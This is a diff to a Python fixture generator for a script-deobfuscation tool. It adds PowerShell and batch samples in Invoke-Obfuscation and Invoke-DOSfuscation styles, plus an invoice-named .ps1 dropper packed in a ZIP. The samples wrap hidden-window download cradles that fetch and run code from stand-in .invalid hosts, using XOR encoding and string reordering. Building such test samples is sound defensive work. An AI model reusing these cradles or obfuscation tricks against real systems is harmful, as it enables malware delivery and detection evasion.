@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # scripts/misc/generate_script_obfuscation_examples.py — fixture generator for
-# the VBScript / VBA / JScript deobfuscation examples:
+# the VBScript / VBA / JScript / PowerShell / cmd.exe deobfuscation examples:
 #
 #   examples/office/obfuscated-macro.docm         a macro whose strings come
 #       from a hex decoder function in a second module, StrReverse and Chr()
@@ -14,6 +14,12 @@
 #       builds its command from Chr() codes and a Replace() of junk
 #   examples/archives/vbs-dropper.zip             a ZIP holding a .vbs that
 #       Executes a Chr()-encoded layer
+#   examples/windows-scripts/ps-invoke-obfuscation.ps1   PowerShell in
+#       Invoke-Obfuscation's shapes: XOR-ed character codes, then -f, ticks
+#       and $ShellId around a download cradle
+#   examples/windows-scripts/cmd-dosfuscation.bat  a batch file in
+#       Invoke-DOSfuscation's reversed shape that starts PowerShell
+#   examples/archives/ps-dropper.zip              a ZIP holding the .ps1 above
 #
 # All of them are inert: the hosts are on the reserved .invalid domain or in
 # documentation ranges, and the VBA p-code is a stand-in, so nothing here
@@ -227,8 +233,61 @@ def vbs_dropper_zip() -> bytes:
     return zip_bytes([('Invoice_2024-0117.vbs', vbs.encode('latin-1'))])
 
 
+# ── PowerShell and cmd.exe ──────────────────────────────────────────────────
+# The shapes Invoke-Obfuscation and Invoke-DOSfuscation write, by hand: the
+# outer layer is character codes XOR-ed with a key and split on junk; the
+# script it runs builds its command names with -f, ticks and the letters of
+# $ShellId; the batch file reads a reversed command a character at a time
+# with delayed expansion and starts PowerShell with a -f reordered script.
+
+def ps_quote(s: str) -> str:
+    return "'" + s.replace("'", "''") + "'"
+
+
+def ps_format(s: str, n: int = 4) -> str:
+    # ('{2}{0}{1}' -f 'b','c','a') — the pieces of s, out of order.
+    step = max(1, -(-len(s) // n))
+    pieces = [s[i:i + step] for i in range(0, len(s), step)]
+    order = list(range(len(pieces)))[::-1]
+    fmt = ''.join('{%d}' % order.index(i) for i in range(len(pieces)))
+    return "('" + fmt + "' -f " + ','.join(ps_quote(pieces[i]) for i in order) + ')'
+
+
+def ps_invoke_obfuscation() -> str:
+    inner = (".(" + ps_format('New-Object') + ") Net.WebClient | Set-Variable w\n"
+             "$u = " + ps_format('https://update.example.invalid/stage2.ps1') + "\n"
+             ".($ShellId[1]+$ShellId[13]+'x') ($w." + "('Down'+'loadString').Invoke($u))\n")
+    key = 0x4B
+    seps = 'qZ%'
+    codes = [str(ord(c) ^ key) for c in inner]
+    body = ''.join(c + seps[i % len(seps)] for i, c in enumerate(codes))[:-1]
+    return ("# Loupe example: inert, the host is on the reserved .invalid domain.\n"
+            "# Invoke-Obfuscation's shapes: XOR-ed character codes split on junk, run by\n"
+            "# the letters of $PSHome; inside, command names built with -f and $ShellId.\n"
+            "&( $PSHome[4]+$PSHome[30]+'x') ( -JoIn('" + body + "'.sPlIt('" + seps + "') | % { [cHaR]( $_ -bXOr 0x" + format(key, 'X') + " ) }))\n")
+
+
+def cmd_dosfuscation_bat() -> str:
+    ps = "iex (" + ps_format("(New-Object Net.WebClient).DownloadString('https://cdn.example.invalid/p.ps1')") + ")"
+    cmd = 'powershell -nop -w hidden -c ' + ps
+    rev = cmd[::-1]
+    n = len(rev)
+    return ('@echo off\r\n'
+            'rem Loupe example: inert, the host is on the reserved .invalid domain.\r\n'
+            'rem Invoke-DOSfuscation\'s reversed shape: the command, backwards, read a character\r\n'
+            'rem at a time with delayed expansion; the PowerShell it starts reorders its pieces.\r\n'
+            '^c^m%COMSPEC:~-5,1% /V:ON /C "set R=' + rev + '&& f^or /L %%i in (' + str(n - 1) + ',-1,0) do set Q=!Q!!R:~%%i,1!&& if %%i==0 c^all %%Q:~3%%"\r\n')
+
+
+def ps_dropper_zip() -> bytes:
+    return zip_bytes([('Invoice_2024-0117.ps1', ps_invoke_obfuscation().encode('latin-1'))])
+
+
 def main():
     out = {
+        EX / 'windows-scripts' / 'ps-invoke-obfuscation.ps1': ps_invoke_obfuscation().encode('latin-1'),
+        EX / 'windows-scripts' / 'cmd-dosfuscation.bat': cmd_dosfuscation_bat().encode('latin-1'),
+        EX / 'archives' / 'ps-dropper.zip': ps_dropper_zip(),
         EX / 'office' / 'obfuscated-macro.docm': obfuscated_macro_docm(),
         EX / 'windows-scripts' / 'execute-onion.vbe': execute_onion_vbe().encode('latin-1'),
         EX / 'windows-scripts' / 'wsh-dropper.js': wsh_dropper_js().encode('latin-1'),
